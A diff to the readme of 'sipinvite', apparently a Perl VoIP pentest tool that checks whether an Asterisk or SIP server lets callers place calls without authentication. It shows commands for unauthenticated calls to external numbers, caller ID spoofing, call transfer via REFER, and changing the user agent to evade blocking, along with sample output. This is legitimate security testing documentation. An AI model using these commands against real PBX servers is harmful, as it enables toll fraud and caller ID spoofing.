@@ -1,14 +1,16 @@
-Sipinvite checks if a server allow us to make calls without authentication. If the SIP server has a bad configuration, it will allows us to make calls to external numbers. Also it can allow us to transfer the call to a second external number.
+Sipinvite checks if a PBX server allows us to make calls without authentication. If the SIP server has an incorrect configuration, it will allow us to make calls to external numbers. It can also allow us to transfer the call to a second external number.
 
-For example, if your Asterisk server has a bad context configuration, you can accept INVITE request with no authorization required. On this case an attacker can make calls without know no user/pass.
+For example, if your Asterisk server has a bad context configuration, you can accept INVITE request without authorization. In this case, an attacker can make calls without knowing any user/pass.
 
 # Features #
 Sipinvite allows us to:
   * Test remotely if a SIP server require authentication to make calls.
   * Make calls without auth if the server has a bad configuration.
-  * Transfer established calls to a second number (1).
+  * Transfer established calls to a second external number (1).
   * Alter the Callerid if the server allows it.
   * Analyze responses using verbose mode.
+  * Allow us to customize the UserAgent.
+  * It can use a valid user/pass to make calls with authentication.
 
 (1) If you can send an INVITE through a bad configured server and the call sound on the target number, it is possible to send a second message (a REFER on this case) to transfer the call to another number:
 
@@ -47,44 +49,49 @@ Usage: perl sipinvite.pl -h <host> -d <dst_number> [options]
 -r  <integer>    = Remote port (default: 5060)
 -t  <integer>    = Transfer call to another number
 -ip <string>     = Source IP (by default it is the same as host)
+-ua <string>     = Customize the UserAgent
 -v               = Verbose (trace information)
 ```
 
-  * Trying to make a call to exten 100 (without auth)
+  * Trying to make a call to the exten 100 (without auth).
 ```
 $perl sipinvite.pl -h 192.168.0.1 -d 100
 ```
-  * Trying to make a call to exten 100 (with auth)
+  * Trying to make a call to the exten 100 (with auth).
 ```
 $perl sipinvite.pl -h 192.168.0.1 -u sipuser -p supersecret -d 100 -r 5080
 ```
-  * Trying to make a call to number 555555555 (without auth) with source number 200
+  * Trying to make a call to the number 555555555 (without auth) with source number 200.
 ```
 $perl sipinvite.pl -h 192.168.0.1 -s 200 -d 555555555 -v
 ```
-  * Trying to make a call to number 555555555 (without auth) and tranfer it to number 666666666
+  * Trying to make a call to the number 555555555 (without auth) and tranfer it to number 666666666.
 ```
 $perl sipinvite.pl -h 192.168.0.1 -d 555555555 -t 666666666
 ```
-  * Trying to make a call to number 555555555 (without auth) using callerid 123456789 and tranfer it to number 666666666
+  * Trying to make a call to the number 555555555 (without auth) using callerid 123456789 and tranfer it to number 666666666.
 ```
 $perl sipinvite.pl -h 192.168.0.1 -d 555555555 -t 666666666 -s 123456789
 ```
+  * Maybe 'pplsip' is a known UserAgent and the system automatically blocks the SIP messages. You can change it with a -ua parameter.
+```
+$ perl sipinvite.pl -h 192.168.0.1 -d 555555555 -t 666666666 -ua myUserAgent
+```
 
 # Examples #
-  * Asterisk server with a context well configured but that allows to make calls without user authentication:
+  * Asterisk server with a well-configured context but that allows us to make calls without user authentication:
 ```
 $ perl sipinvite.pl -h 192.168.0.55 -d 0034666666666
 [+] Sending INVITE 100 => 0034666666666
 [-] 404 Not Found
 ```
 
-On the Asterisk console you can see something similar to:
+On the Asterisk console you can see something similar to this:
 ```
 NOTICE[1034]: chan_sip.c:22753 handle_request_invite: Call from '' (X.X.X.X:5070) to extension '0034666666666' rejected because extension not found in context 'default'.
 ```
 
-  * Asterisk server with a context bad configured and that also allows to make calls without user authentication:
+  * Asterisk server with a bad-configured context and that also allows us to make calls without user authentication:
 ```
 $ perl sipinvite.pl -h 192.168.0.55 -d 0034666666666
 [+] Sending INVITE 100 => 0034666666666
@@ -93,7 +100,7 @@ $ perl sipinvite.pl -h 192.168.0.55 -d 0034666666666
 [-] 200 OK
 ```
 
-On the Asterisk console you can see something similar to:
+On the Asterisk console you can see something similar to this:
 ```
   == Using SIP RTP CoS mark 5
     -- Executing [0034666666666@default:1] Dial("SIP/192.160.0.55-00000001", "SIP/trunk/0034666666666,30") in new stack
@@ -113,7 +120,7 @@ $ perl sipinvite.pl -h 192.168.0.55 -d 0034666666666 -t 0034777777777
 [-] 202 Accepted
 ```
 
-On the Asterisk console you can see something similar to:
+On the Asterisk console you can see something similar to this:
 ```
   == Using SIP RTP CoS mark 5
     -- Executing [0034666666666@default:1] Dial("SIP/192.168.0.55-00000000", "SIP/trunk/0034666666666,30") in new stack
